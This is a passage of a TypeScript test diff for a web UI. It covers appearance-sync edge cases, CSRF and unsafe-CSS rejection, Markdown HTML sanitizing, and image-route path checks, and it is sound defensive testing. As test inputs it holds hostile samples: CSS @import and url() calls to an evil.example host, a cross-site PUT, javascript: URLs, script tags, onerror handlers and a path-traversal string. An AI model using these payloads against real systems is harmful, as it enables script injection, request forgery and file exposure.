+      ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG),
+      preset: 'paper',
+      accent: 'emerald',
+      customCss: r50Css,
+      customCssEnabled: true,
+      workspaceAccents: { [repoWs.id]: 'amber' },
+    };
+
+    // Case 4a: Auto-migration PUT fails 500 -> other device updates server -> page reload MUST NOT overwrite server
+    await new AppearanceStore({ filePath: r50FilePath }).saveAppearance(legacyServerCfg);
+    const hFailReload = createR50Harness(legacyServerCfg, { failPutStatus: 500 });
+    await executeAppearanceRefresh(hFailReload.syncHost);
+    assert.equal(await hFailReload.maybeAutoMigrate(), true);
+    assert.equal(hFailReload.getPutCount(), 1);
+    assert.equal(hFailReload.hState.pendingSync, false);
+    assert.equal(readCachedAppearanceState(hFailReload.localStore).pendingSync, false);
+    assert.deepEqual(readCachedAppearanceState(hFailReload.localStore).config.workspaceAccents, { repo: 'rose' });
+    assert.equal(resolveEffectiveAccent(hFailReload.hState.config, repoWs, r50Workspaces), 'rose');
+
+    // Another device saves newer paper/emerald + CSS + ID-keyed amber
+    await new AppearanceStore({ filePath: r50FilePath }).saveAppearance(otherDeviceCfg);
+
+    // Reload original page (reads persisted localStore from failed migration tab)
+    const hReloadedTab = createR50Harness(legacyServerCfg, { existingStorage: hFailReload.localStore });
+    assert.equal(hReloadedTab.hState.pendingSync, false);
+    await executeAppearanceRefresh(hReloadedTab.syncHost);
+    assert.equal(await hReloadedTab.maybeAutoMigrate(), false);
+    assert.equal(hReloadedTab.getPutCount(), 0, 'Reload after failed migration must not push stale classic config');
+    const diskAfterReload = new AppearanceStore({ filePath: r50FilePath }).getAppearance().config;
+    assert.equal(diskAfterReload.preset, 'paper');
+    assert.equal(diskAfterReload.accent, 'emerald');
+    assert.equal(diskAfterReload.customCss, r50Css);
+    assert.equal(diskAfterReload.customCssEnabled, true);
+    assert.deepEqual(diskAfterReload.workspaceAccents, { [repoWs.id]: 'amber' });
+
+    // Case 4b: Auto-migration PUT fails 500 -> other device updates server -> same-tab foreground sync (visibilitychange)
+    await new AppearanceStore({ filePath: r50FilePath }).saveAppearance(legacyServerCfg);
+    const hFailFg = createR50Harness(legacyServerCfg, { failPutStatus: 500 });
+    await executeAppearanceRefresh(hFailFg.syncHost);
+    assert.equal(await hFailFg.maybeAutoMigrate(), true);
+    assert.equal(hFailFg.getPutCount(), 1);
+    assert.equal(hFailFg.hState.pendingSync, false);
+
+    // Another device updates server; original tab returns to foreground
+    await new AppearanceStore({ filePath: r50FilePath }).saveAppearance(otherDeviceCfg);
+    hFailFg.setFailPutStatus(null);
+    await executeAppearanceRefresh(hFailFg.syncHost);
+    assert.equal(await hFailFg.maybeAutoMigrate(), false);
+    assert.equal(hFailFg.getPutCount(), 1, 'Foreground refresh must adopt other-device config with zero overwrite PUT');
+    assert.equal(hFailFg.hState.config.preset, 'paper');
+    assert.equal(hFailFg.hState.config.accent, 'emerald');
+    assert.equal(hFailFg.hState.config.customCss, r50Css);
+    assert.equal(hFailFg.hState.config.customCssEnabled, true);
+    assert.deepEqual(hFailFg.hState.config.workspaceAccents, { [repoWs.id]: 'amber' });
+    const diskAfterFg = new AppearanceStore({ filePath: r50FilePath }).getAppearance().config;
+    assert.equal(diskAfterFg.preset, 'paper');
+    assert.equal(diskAfterFg.accent, 'emerald');
+    assert.equal(diskAfterFg.customCss, r50Css);
+    assert.equal(diskAfterFg.customCssEnabled, true);
+    assert.deepEqual(diskAfterFg.workspaceAccents, { [repoWs.id]: 'amber' });
+
+    // Case 4c: Auto-migration PUT fails 500 -> server recovers with legacy key still present -> next server sync re-evaluates & migrates
+    await new AppearanceStore({ filePath: r50FilePath }).saveAppearance(legacyServerCfg);
+    const hRetryNextSync = createR50Harness(legacyServerCfg, { failPutStatus: 500 });
+    await executeAppearanceRefresh(hRetryNextSync.syncHost);
+    assert.equal(await hRetryNextSync.maybeAutoMigrate(), true);
+    assert.equal(hRetryNextSync.getPutCount(), 1);
+    // Without a new server sync, repeated effect runs do NOT spam retries
+    assert.equal(await hRetryNextSync.maybeAutoMigrate(), false);
+    assert.equal(hRetryNextSync.getPutCount(), 1);
+    // Server recovers and foreground refresh pulls fresh config (bumping syncSeq) -> migration succeeds once
+    hRetryNextSync.setFailPutStatus(null);
+    await executeAppearanceRefresh(hRetryNextSync.syncHost);
+    assert.equal(await hRetryNextSync.maybeAutoMigrate(), true);
+    assert.equal(hRetryNextSync.getPutCount(), 2);
+    const diskAfterRetry = new AppearanceStore({ filePath: r50FilePath }).getAppearance().config;
+    assert.deepEqual(diskAfterRetry.workspaceAccents, { [repoWs.id]: 'rose' });
+
+    // Case 4d: Auto-migration PUT 404 never stages pendingSync=true, while a real user edit failing 500 still retries on refresh
+    await new AppearanceStore({ filePath: r50FilePath }).saveAppearance(legacyServerCfg);
+    const h404AndUserRetry = createR50Harness(legacyServerCfg, { failPutStatus: 404 });
+    await executeAppearanceRefresh(h404AndUserRetry.syncHost);
+    assert.equal(await h404AndUserRetry.maybeAutoMigrate(), true);
+    assert.equal(h404AndUserRetry.hState.pendingSync, false);
+    assert.equal(readCachedAppearanceState(h404AndUserRetry.localStore).pendingSync, false);
+
+    // Real user edit fails 500 -> keeps pendingSync=true and pushes cleanly on next refresh
+    h404AndUserRetry.setFailPutStatus(500);
+    const realEditFail = await executeAppearanceSave(h404AndUserRetry.syncHost, (base) => ({
+      ...base,
+      preset: 'oled',
+      accent: 'cyan',
+    }));
+    assert.equal(realEditFail.ok, false);
+    assert.equal(h404AndUserRetry.hState.pendingSync, true);
+    assert.equal(readCachedAppearanceState(h404AndUserRetry.localStore).pendingSync, true);
+    h404AndUserRetry.setFailPutStatus(null);
+    await executeAppearanceRefresh(h404AndUserRetry.syncHost);
+    assert.equal(h404AndUserRetry.hState.pendingSync, false);
+    const diskAfterUserRetry = new AppearanceStore({ filePath: r50FilePath }).getAppearance().config;
+    assert.equal(diskAfterUserRetry.preset, 'oled');
+    assert.equal(diskAfterUserRetry.accent, 'cyan');
+
+    // P3-01 (20261214_04): Clicking chip remove ("×") on a unique legacy workspace name while auto-migration
+    // PUT #1 is in flight MUST still remove the migrated workspace.id binding upon FIFO rebase (no resurrection).
+    await new AppearanceStore({ filePath: r50FilePath }).saveAppearance(legacyServerCfg);
+    const hInFlightRemove = createR50Harness(legacyServerCfg, { holdFirstPut: true });
+    await executeAppearanceRefresh(hInFlightRemove.syncHost);
+    const migPromise = hInFlightRemove.maybeAutoMigrate();
+    await hInFlightRemove.firstPutStarted;
+
+    // While migration PUT #1 (repo -> repoWs.id) is paused, user clicks "×" on legacy chip 'repo'
+    assert.deepEqual(hInFlightRemove.hState.config.workspaceAccents, { repo: 'rose' });
+    const removeRepoUpdater = buildRemoveWorkspaceAccentUpdater(
+      'repo',
+      hInFlightRemove.hState.config.workspaceAccents,
+      r50Workspaces
+    );
+    const removePromise = executeAppearanceSave(hInFlightRemove.syncHost, (base) => ({
+      ...base,
+      workspaceAccents: removeRepoUpdater(base.workspaceAccents),
+    }));
+    // Optimistic state immediately clears chip and falls back to global accent
+    assert.deepEqual(hInFlightRemove.hState.config.workspaceAccents, {});
+    assert.equal(resolveEffectiveAccent(hInFlightRemove.hState.config, repoWs, r50Workspaces), 'indigo');
+
+    // Release migration PUT #1 -> both PUT #1 (migration) and PUT #2 (rebased removal) complete
+    hInFlightRemove.releaseFirstPut();
+    const [migDidRun, removeRes] = await Promise.all([migPromise, removePromise]);
+    assert.equal(migDidRun, true);
+    assert.equal(removeRes.ok, true);
+    const payloads = hInFlightRemove.getPutPayloads();
+    assert.equal(payloads.length, 2);
+    assert.deepEqual(payloads[0].workspaceAccents, { [repoWs.id]: 'rose' });
+    assert.deepEqual(payloads[1].workspaceAccents, {}, 'Second PUT must remove migrated workspace.id binding');
+    assert.deepEqual(hInFlightRemove.hState.config.workspaceAccents, {});
+    assert.equal(resolveEffectiveAccent(hInFlightRemove.hState.config, repoWs, r50Workspaces), 'indigo');
+    assert.deepEqual(readCachedAppearanceState(hInFlightRemove.localStore).config.workspaceAccents, {});
+    assert.equal(readCachedAppearanceState(hInFlightRemove.localStore).pendingSync, false);
+    const diskAfterInFlightRemove = new AppearanceStore({ filePath: r50FilePath }).getAppearance().config;
+    assert.deepEqual(diskAfterInFlightRemove.workspaceAccents, {});
+
+    // Ambiguous duplicate names and shadowed legacy keys alongside explicit ID bindings keep safe literal removal
+    const ambigAccents = { web: 'cyan' as const, [wsA.id]: 'rose' as const, [wsB.id]: 'amber' as const };
+    assert.equal(resolveWorkspaceAccentRemovalTarget('web', ambigAccents, multiWs), null);
+    assert.deepEqual(
+      buildRemoveWorkspaceAccentUpdater('web', ambigAccents, multiWs)(ambigAccents),
+      { [wsA.id]: 'rose', [wsB.id]: 'amber' }
+    );
+    assert.equal(resolveWorkspaceAccentRemovalTarget(wsA.id, ambigAccents, multiWs)?.id, wsA.id);
+    assert.deepEqual(
+      buildRemoveWorkspaceAccentUpdater(wsA.id, ambigAccents, multiWs)(ambigAccents),
+      { web: 'cyan', [wsB.id]: 'amber' }
+    );
+    const shadowedAccents = { repo: 'rose' as const, [repoWs.id]: 'amber' as const };
+    assert.equal(resolveWorkspaceAccentRemovalTarget('repo', shadowedAccents, r50Workspaces), null);
+    assert.deepEqual(
+      buildRemoveWorkspaceAccentUpdater('repo', shadowedAccents, r50Workspaces)(shadowedAccents),
+      { [repoWs.id]: 'amber' }
+    );
+    assert.equal(resolveWorkspaceAccentRemovalTarget(repoWs.id, shadowedAccents, r50Workspaces)?.id, repoWs.id);
+    assert.deepEqual(
+      buildRemoveWorkspaceAccentUpdater(repoWs.id, shadowedAccents, r50Workspaces)(shadowedAccents),
+      {}
+    );
+  } finally {
+    await fs.rm(r50TmpDir, { recursive: true, force: true });
+  }
+
+  // 6. Composer 3-state hysteresis layout state machine
+  let layout = INITIAL_COMPOSER_LAYOUT_STATE;
+  // State 1 -> State 2 (short single line stays compact single-row pill)
+  layout = resolveComposerLayoutState(layout, { text: '字数较少', attachmentCount: 0, visuallyWrapped: false });
+  assert.deepEqual(layout, { expanded: false, tall: false });
+  // Trigger State 3 via visual wrap
+  layout = resolveComposerLayoutState(layout, { text: '一段很长的单行文本触发折行', attachmentCount: 0, visuallyWrapped: true });
+  assert.deepEqual(layout, { expanded: true, tall: false });
+  // Hysteresis lock: deleting characters (even down to 1 char, no wrap) MUST stay in State 3
+  const tallState = { ...layout, tall: true };
+  const afterTrim = resolveComposerLayoutState(tallState, { text: '字', attachmentCount: 0, visuallyWrapped: false });
+  assert.deepEqual(afterTrim, { expanded: true, tall: true });
+  // Only completely clearing text + attachments resets to State 1 (including clearing tall mode)
+  const afterClear = resolveComposerLayoutState(afterTrim, { text: '', attachmentCount: 0, visuallyWrapped: false });
+  assert.deepEqual(afterClear, { expanded: false, tall: false });
+  // Trigger State 3 via explicit newline or attachments
+  assert.deepEqual(
+    resolveComposerLayoutState(INITIAL_COMPOSER_LAYOUT_STATE, { text: 'a\nb', attachmentCount: 0, visuallyWrapped: false }),
+    { expanded: true, tall: false }
+  );
+  assert.deepEqual(
+    resolveComposerLayoutState(INITIAL_COMPOSER_LAYOUT_STATE, { text: '', attachmentCount: 1, visuallyWrapped: false }),
+    { expanded: true, tall: false }
+  );
+});
+
+test('P2-5: AppearanceStore atomic persistence & GET/PUT /api/appearance validation + Cookie CSRF enforcement', async () => {
+  const tmpDir = await fs.mkdtemp(path.join(os.tmpdir(), 'agy-webui-appearance-'));
+  const filePath = path.join(tmpDir, APPEARANCE_FILE_NAME);
+  try {
+    const store = new AppearanceStore({ filePath });
+    const init = store.getAppearance();
+    assert.equal(init.isDefault, true);
+    assert.equal(init.config.preset, 'classic');
+
+    // Save valid custom appearance and verify reload persistence
+    const saved = store.saveAppearance({
+      preset: 'terminal',
+      accent: 'emerald',
+      chatLayout: 'stream',
+      ambientGlow: false,
+      viewTransition: true,
+      workspaceAccents: { demo: 'cyan' },
+      customTokens: { dark: { bg: '#050807' } },
+      customCss: '.agy-topbar { opacity: 0.98; }',
+      customCssEnabled: true,
+    });
+    assert.equal(saved.isDefault, false);
+    assert.equal(saved.config.preset, 'terminal');
+
+    const reloaded = new AppearanceStore({ filePath });
+    assert.equal(reloaded.getAppearance().isDefault, false);
+    assert.equal(reloaded.getAppearance().config.accent, 'emerald');
+    assert.equal(reloaded.getAppearance().config.customCssEnabled, true);
+
+    // Reject unsafe CSS & preserve in-memory state
+    assert.throws(
+      () => store.saveAppearance({ customCss: '@import "https://evil.example/x.css";', customCssEnabled: true }),
+      (err: unknown) => err instanceof AppearanceStoreError && err.statusCode === 400
+    );
+    assert.equal(store.getAppearance().config.preset, 'terminal');
+
+    // Corrupt file falls back gracefully
+    const corruptPath = path.join(tmpDir, 'corrupt.json');
+    await fs.writeFile(corruptPath, '{bad json', 'utf8');
+    const corruptStore = new AppearanceStore({ filePath: corruptPath });
+    assert.equal(corruptStore.getAppearance().isDefault, true);
+
+    // HTTP routes + Cookie CSRF protection
+    const token = 'appearance-route-token-1234567890';
+    const auth = new AuthService(token, 'off');
+    const routeStore = new AppearanceStore({ filePath: path.join(tmpDir, 'route-appearance.json') });
+    const app = express();
+    app.use(express.json({ limit: '2mb' }));
+    app.use(
+      '/api',
+      createApiRouter({
+        config: {
+          host: '127.0.0.1',
+          port: 0,
+          authToken: token,
+          authTokenFile: path.join(tmpDir, '.token'),
+          agyBin: 'agy',
+          agySettingsPath: path.join(tmpDir, 'settings.json'),
+          applyCliPermissions: false,
+          processPerSession: false,
+          projectRoot: tmpDir,
+          childEnv: {},
+          trustProxy: 'off',
+          allowedOrigins: [],
+          authGlobalMaxFailures: 20,
+          authGlobalWindowMs: 60_000,
+          extraLogDirs: [],
+          enableSelfUpdate: false,
+          updateCheckCacheTtlSec: 1800,
+        } as unknown as ServerConfig,
+        auth,
+        acp: { getStatus: () => ({ connected: true, version: '1.5.29', serverName: 'agy' }) } as unknown as AcpClient,
+        cli: {} as unknown as CliBridge,
+        workspaces: { listTrusted: () => [] } as unknown as WorkspaceService,
+        sessions: {} as unknown as SessionManager,
+        appearance: routeStore,
+      })
+    );
+
+    const server = await new Promise<http.Server>((resolve) => {
+      const s = app.listen(0, '127.0.0.1', () => resolve(s));
+    });
+    try {
+      const addr = server.address();
+      assert.ok(addr && typeof addr === 'object');
+      const base = `http://127.0.0.1:${addr.port}`;
+
+      const loginRes = await fetch(`${base}/api/auth/login`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ token }),
+      });
+      assert.equal(loginRes.status, 200);
+      const setCookie = loginRes.headers.get('set-cookie') || '';
+      const cookieHeader = setCookie.split(';')[0];
+
+      // GET /api/appearance -> 200 default
+      const getInit = await fetch(`${base}/api/appearance`, {
+        headers: { Authorization: `Bearer ${token}` },
+      });
+      assert.equal(getInit.status, 200);
+      const initBody = (await getInit.json()) as { isDefault: boolean; config: AppearanceConfig };
+      assert.equal(initBody.isDefault, true);
+
+      // Cross-origin Cookie PUT -> 403 CSRF rejection
+      const csrfRes = await fetch(`${base}/api/appearance`, {
+        method: 'PUT',
+        headers: {
+          Cookie: cookieHeader,
+          Origin: 'https://evil.example.com',
+          'Sec-Fetch-Site': 'cross-site',
+          'Content-Type': 'application/json',
+        },
+        body: JSON.stringify({ config: { preset: 'oled' } }),
+      });
+      assert.equal(csrfRes.status, 403);
+      assert.equal(routeStore.getAppearance().isDefault, true);
+
+      // Same-origin Cookie PUT -> 200 persisted
+      const okPut = await fetch(`${base}/api/appearance`, {
+        method: 'PUT',
+        headers: {
+          Cookie: cookieHeader,
+          Origin: base,
+          'Sec-Fetch-Site': 'same-origin',
+          'Content-Type': 'application/json',
+        },
+        body: JSON.stringify({ config: { preset: 'aura', accent: 'cyan', chatLayout: 'stream' } }),
+      });
+      assert.equal(okPut.status, 200);
+      const putBody = (await okPut.json()) as { isDefault: boolean; config: AppearanceConfig };
+      assert.equal(putBody.isDefault, false);
+      assert.equal(putBody.config.preset, 'aura');
+      assert.equal(putBody.config.accent, 'cyan');
+
+      // Unsafe CSS PUT -> 400
+      const badCssPut = await fetch(`${base}/api/appearance`, {
+        method: 'PUT',
+        headers: { Authorization: `Bearer ${token}`, 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          config: { customCss: 'body { background: url(https://evil.example/a.png); }', customCssEnabled: true },
+        }),
+      });
+      assert.equal(badCssPut.status, 400);
+
+      // Oversized CSS PUT -> 413
+      const bigCssPut = await fetch(`${base}/api/appearance`, {
+        method: 'PUT',
+        headers: { Authorization: `Bearer ${token}`, 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          config: { customCss: `/* ${'x'.repeat(MAX_CUSTOM_CSS_BYTES + 10)} */`, customCssEnabled: true },
+        }),
+      });
+      assert.equal(bigCssPut.status, 413);
+    } finally {
+      await new Promise<void>((resolve) => server.close(() => resolve()));
+    }
+  } finally {
+    await fs.rm(tmpDir, { recursive: true, force: true });
+  }
+});
+
+test('Markdown safe HTML whitelist transformer, Shields badge parser, and workspace image route security', async () => {
+  // 1. Shields.io badge parsing (offline rendering without relaxing CSP)
+  const nodeBadge = parseShieldsBadge(
+    'https://img.shields.io/badge/Node.js-20.19%2B%20%7C%2022.13%2B%20%7C%2024%2B-339933?style=flat-square&logo=node.js&logoColor=white',
+    'Node.js 20.19+'
+  );
+  assert.deepEqual(nodeBadge, {
+    label: 'Node.js',
+    message: '20.19+ | 22.13+ | 24+',
+    colorHex: '#339933',
+  });
+  const protoBadge = parseShieldsBadge(
+    'https://img.shields.io/badge/Protocol-Official%20ACP-4f46e5?style=flat-square'
+  );
+  assert.deepEqual(protoBadge, {
+    label: 'Protocol',
+    message: 'Official ACP',
+    colorHex: '#4f46e5',
+  });
+  const hyphenBadge = parseShieldsBadge('https://img.shields.io/badge/build--status-passing_ok-brightgreen');
+  assert.deepEqual(hyphenBadge, {
+    label: 'build-status',
+    message: 'passing ok',
+    colorHex: '#4c1',
+  });
+  assert.equal(parseShieldsBadge('https://example.com/image.png', 'pic'), null);
+
+  // 2. Safe HTML URL & attribute sanitization
+  assert.equal(sanitizeSafeHtmlUrl('./README.md'), './README.md');
+  assert.equal(sanitizeSafeHtmlUrl('docs/assets/desktop-light.png'), 'docs/assets/desktop-light.png');
+  assert.equal(sanitizeSafeHtmlUrl('https://github.com/kjqg-cn/agy-webui'), 'https://github.com/kjqg-cn/agy-webui');
+  assert.equal(sanitizeSafeHtmlUrl('javascript:alert(1)'), null);
+  assert.equal(sanitizeSafeHtmlUrl('java\nscript:alert(1)'), null);
+  assert.equal(sanitizeSafeHtmlUrl('data:text/html,<script>alert(1)</script>'), null);
+  assert.equal(sanitizeSafeHtmlUrl('//evil.example/a.png'), null);
+
+  const tdProps = sanitizeHtmlElementProperties('td', {
+    align: 'CENTER',
+    width: '36%',
+    colspan: '2',
+    onclick: 'alert(1)',
+    style: 'color:red',
+  });
+  assert.deepEqual(tdProps, { dataAlign: 'center', colSpan: 2, width: '36%' });
+
+  const sourceProps = sanitizeHtmlElementProperties('source', {
+    media: '(prefers-color-scheme: dark)',
+    srcset: 'docs/assets/desktop-dark.png 2x',
+    onerror: 'alert(1)',
+  });
+  assert.deepEqual(sourceProps, {
+    dataMedia: '(prefers-color-scheme: dark)',
+    dataSrcset: 'docs/assets/desktop-dark.png',
+  });
+
+  // 3. Tree transformer: paired open/close tags, comments, dangerous block stripping, and non-HTML placeholder preservation
+  const fakeBlockParser = (): SimpleDomNodeLike[] => [
+    {
+      nodeType: 1,
+      nodeName: 'DIV',
+      attributes: [
+        { name: 'align', value: 'center' },
+        { name: 'onclick', value: 'alert(1)' },
+      ],
+      childNodes: [
+        {
+          nodeType: 1,
+          nodeName: 'SCRIPT',
+          childNodes: [{ nodeType: 3, nodeName: '#text', textContent: 'alert(1)' }],
+        },
+        {
+          nodeType: 1,
+          nodeName: 'IMG',
+          attributes: [
+            { name: 'src', value: 'public/icon.svg' },
+            { name: 'width', value: '64' },
+            { name: 'onerror', value: 'alert(1)' },
+          ],
+        },
+        {
+          nodeType: 1,
+          nodeName: 'A',
+          attributes: [{ name: 'href', value: 'javascript:alert(1)' }],
+          childNodes: [{ nodeType: 3, nodeName: '#text', textContent: 'bad-link' }],
+        },
+      ],
+    },
+  ];
+
+  const tree: HastRootNode = {
+    type: 'root',
+    children: [
+      { type: 'raw', value: '<!-- internal comment -->' },
+      { type: 'raw', value: '<div align="center"><script>alert(1)</script><img src="public/icon.svg" width="64" onerror="alert(1)" /></div>' },
+      { type: 'raw', value: '<details open>' },
+      { type: 'raw', value: '<summary>' },
+      { type: 'text', value: 'More' },
+      { type: 'raw', value: '</summary>' },
+      { type: 'element', tagName: 'p', properties: {}, children: [{ type: 'text', value: 'Body' }] },
+      { type: 'raw', value: '</details>' },
+      { type: 'raw', value: '<br />' },
+      // Technical placeholder tag MUST remain raw/text (never swallowed)
+      { type: 'raw', value: '<Tailscale-IP>' },
+    ],
+  };
+
+  transformSafeHtmlTree(tree, fakeBlockParser);
+  // Comment removed, 4 remaining top-level nodes: div, details, br, raw(<Tailscale-IP>)
+  assert.equal(tree.children.length, 4);
+
+  const divNode = tree.children[0] as HastElementNode;
+  assert.equal(divNode.type, 'element');
+  assert.equal(divNode.tagName, 'div');
+  assert.deepEqual(divNode.properties, { dataAlign: 'center' });
+  // Script subtree stripped; img + a retained without dangerous attrs/href
+  assert.equal(divNode.children.length, 2);
+  const imgNode = divNode.children[0] as HastElementNode;
+  assert.equal(imgNode.tagName, 'img');
+  assert.deepEqual(imgNode.properties, { src: 'public/icon.svg', width: '64' });
+  const aNode = divNode.children[1] as HastElementNode;
+  assert.equal(aNode.tagName, 'a');
+  assert.equal('href' in aNode.properties, false);
+
+  const detailsNode = tree.children[1] as HastElementNode;
+  assert.equal(detailsNode.tagName, 'details');
+  assert.equal(detailsNode.properties.open, true);
+  assert.equal((detailsNode.children[0] as HastElementNode).tagName, 'summary');
+
+  const brNode = tree.children[2] as HastElementNode;
+  assert.equal(brNode.tagName, 'br');
+
+  const placeholderNode = tree.children[3];
+  assert.equal(placeholderNode.type, 'raw');
+  assert.equal(placeholderNode.value, '<Tailscale-IP>');
+
+  // 3b. R44-07: Real ReactMarkdown + remark-gfm + rehypeSafeHtml end-to-end rendering for
+  // multi-tag unbalanced raw HTML blocks (standard GitHub <details> with blank lines & nesting)
+  const renderSafeMd = (md: string) =>
+    renderToStaticMarkup(
+      React.createElement(
+        ReactMarkdown,
+        { remarkPlugins: [remarkGfm], rehypePlugins: [rehypeSafeHtml] },
+        md
+      )
+    );
+
+  const detailsHtml = renderSafeMd('<details>\n<summary>More</summary>\n\n**hidden body**\n\n</details>');
+  assert.match(detailsHtml, /<details>[\s\S]*<summary>More<\/summary>[\s\S]*<p><strong>hidden body<\/strong><\/p>[\s\S]*<\/details>/);
+  assert.equal(detailsHtml.includes('&lt;/details&gt;'), false);
+
+  const nestedDetailsHtml = renderSafeMd(
+    '<details open>\n<summary>Outer</summary>\n\n<details>\n<summary>Inner</summary>\n\n**inner text**\n\n</details>\n\n</details>'
+  );
+  assert.match(
+    nestedDetailsHtml,
+    /<details open="">[\s\S]*<summary>Outer<\/summary>[\s\S]*<details>[\s\S]*<summary>Inner<\/summary>[\s\S]*<strong>inner text<\/strong>[\s\S]*<\/details>[\s\S]*<\/details>/
+  );
+  assert.equal(nestedDetailsHtml.includes('&lt;/details&gt;'), false);
+
+  // Dangerous <script> inside unbalanced <details> raw block MUST be stripped cleanly
+  const xssDetailsHtml = renderSafeMd(
+    '<details>\n<summary>Safe<script>alert(1)</script></summary>\n\n**clean body**\n\n</details>'
+  );
+  assert.match(xssDetailsHtml, /<details>[\s\S]*<summary>Safe<\/summary>[\s\S]*<strong>clean body<\/strong>[\s\S]*<\/details>/);
+  assert.equal(xssDetailsHtml.includes('<script'), false);
+  assert.equal(xssDetailsHtml.includes('alert(1)'), false);
+
+  // Combined closing raw node (`</summary>\n</details>`) pairs cleanly with outer opens
+  const combinedCloseTree: HastRootNode = {
+    type: 'root',
+    children: [
+      { type: 'raw', value: '<details>\n<summary>Head' },
+      { type: 'raw', value: '</summary>\n</details>' },
+    ],
+  };
+  transformSafeHtmlTree(combinedCloseTree, fakeBlockParser);
+  assert.equal(combinedCloseTree.children.length, 1);
+  const combinedDetails = combinedCloseTree.children[0] as HastElementNode;
+  assert.equal(combinedDetails.tagName, 'details');
+  assert.equal((combinedDetails.children.find((n) => n.type === 'element') as HastElementNode)?.tagName, 'summary');
+
+  // 4. GET /api/workspaces/image security: trusted PNG/SVG (with sandbox CSP), reject non-images / escape / log dirs
+  const tmpRoot = await fs.mkdtemp(path.join(os.tmpdir(), 'agy-webui-ws-img-'));
+  const trustedWs = path.join(tmpRoot, 'repo');
+  const outsideDir = path.join(tmpRoot, 'outside');
+  const logDir = path.join(tmpRoot, 'logs');
+  const settingsPath = path.join(tmpRoot, 'settings.json');
+  try {
+    await fs.mkdir(path.join(trustedWs, 'docs', 'assets'), { recursive: true });
+    await fs.mkdir(outsideDir, { recursive: true });
+    await fs.mkdir(logDir, { recursive: true });
+    await fs.writeFile(settingsPath, JSON.stringify({ trustedWorkspaces: [trustedWs] }), 'utf8');
+
+    const pngBytes = Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a]);
+    const svgBytes = Buffer.from('<svg xmlns="http://www.w3.org/2000/svg"><circle r="4"/></svg>', 'utf8');
+    await fs.writeFile(path.join(trustedWs, 'docs', 'assets', 'shot.png'), pngBytes);
+    await fs.writeFile(path.join(trustedWs, 'icon.svg'), svgBytes);
+    await fs.writeFile(path.join(trustedWs, 'notes.md'), '# hello', 'utf8');
+    await fs.writeFile(path.join(outsideDir, 'secret.png'), pngBytes);
+    await fs.writeFile(path.join(logDir, 'diag.png'), pngBytes);
+
+    const token = 'image-route-test-token-1234567890';
+    const auth = new AuthService(token, 'off');
+    const cfg = {
+      projectRoot: tmpRoot,
+      agySettingsPath: settingsPath,
+      extraWorkspaces: [],
+      extraLogDirs: [logDir],
+      allowedOrigins: [],
+      trustProxy: 'off' as const,
+      applyCliPermissions: true,
+      processPerSession: false,
+      quotaCacheTtlSec: 300,
+      updateCheckCacheTtlSec: 1800,
+    } as unknown as ServerConfig;
+    const wsSvc = new WorkspaceService(cfg);
+    const app = express();
+    app.use(express.json());
+    app.use(
+      '/api',
+      createApiRouter({
+        config: cfg,
+        auth,
+        acp: {} as never,
+        cli: {} as never,
+        workspaces: wsSvc,
+        sessions: {} as never,
+        attachments: {} as never,
+        snippets: new SnippetStore({ filePath: path.join(tmpRoot, 'snippets.json') }),
+        appearance: new AppearanceStore({ filePath: path.join(tmpRoot, 'appearance.json') }),
+        bootId: 'boot-img-1',
+        webuiVersion: '0.2.1',
+      })
+    );
+    const server = http.createServer(app);
+    await new Promise<void>((resolve) => server.listen(0, '127.0.0.1', () => resolve()));
+    const addr = server.address();
+    assert.ok(addr && typeof addr !== 'string');
+    const base = `http://127.0.0.1:${addr.port}`;
+
+    try {
+      // Trusted PNG
+      const pngRes = await fetch(
+        `${base}/api/workspaces/image?cwd=${encodeURIComponent(trustedWs)}&path=${encodeURIComponent('docs/assets/shot.png')}`,
+        { headers: { Authorization: `Bearer ${token}` } }
+      );
+      assert.equal(pngRes.status, 200);
+      assert.equal(pngRes.headers.get('content-type'), 'image/png');
+      assert.equal(pngRes.headers.get('x-content-type-options'), 'nosniff');
+      assert.equal(pngRes.headers.get('cache-control'), 'private, no-store');
+      assert.equal(pngRes.headers.get('content-security-policy'), null);
+      assert.deepEqual(Buffer.from(await pngRes.arrayBuffer()), pngBytes);
+
+      // Trusted SVG MUST include sandbox CSP
+      const svgRes = await fetch(
+        `${base}/api/workspaces/image?cwd=${encodeURIComponent(trustedWs)}&path=${encodeURIComponent('icon.svg')}`,
+        { headers: { Authorization: `Bearer ${token}` } }
+      );
+      assert.equal(svgRes.status, 200);
+      assert.equal(svgRes.headers.get('content-type'), 'image/svg+xml');
+      assert.equal(svgRes.headers.get('content-security-policy'), 'sandbox');
+
+      // Non-image text file -> 415
+      const mdRes = await fetch(
+        `${base}/api/workspaces/image?cwd=${encodeURIComponent(trustedWs)}&path=${encodeURIComponent('notes.md')}`,
+        { headers: { Authorization: `Bearer ${token}` } }
+      );
+      assert.equal(mdRes.status, 415);
+
+      // Path traversal outside trusted workspace -> 403
+      const escapeRes = await fetch(
+        `${base}/api/workspaces/image?cwd=${encodeURIComponent(trustedWs)}&path=${encodeURIComponent('../outside/secret.png')}`,
+        { headers: { Authorization: `Bearer ${token}` } }
+      );
+      assert.equal(escapeRes.status, 403);
+
+      // EXTRA_LOG_DIRS image MUST be rejected -> 403
+      const logImgRes = await fetch(
+        `${base}/api/workspaces/image?path=${encodeURIComponent(path.join(logDir, 'diag.png'))}`,
+        { headers: { Authorization: `Bearer ${token}` } }
+      );
+      assert.equal(logImgRes.status, 403);
+    } finally {
+      await new Promise<void>((resolve) => server.close(() => resolve()));
+    }
+  } finally {
+    await fs.rm(tmpRoot, { recursive: true, force: true });
+  }
+});
+
+test('useAgyWebUI keeps activeSessionRef / workspace refs strictly synchronous (no passive useEffect ref-rewind dropping streaming deltas)', async () => {
+  const hookSource = await fs.readFile(path.resolve('client/hooks/useAgyWebUI.ts'), 'utf8');
+
+  // Guard against React passive useEffect rewinding refs backwards between commit and effect flush
+  // when WebSocket streaming `block_text_delta` chunks arrive faster than paint+effect execution.
+  assert.equal(
+    /useEffect\(\s*\(\)\s*=>\s*\{[\s\S]{0,160}activeSessionRef\.current\s*=\s*activeSession\b/.test(hookSource),
+    false,
+    'activeSessionRef must never be overwritten from a passive useEffect([activeSession])'
+  );
+  assert.equal(
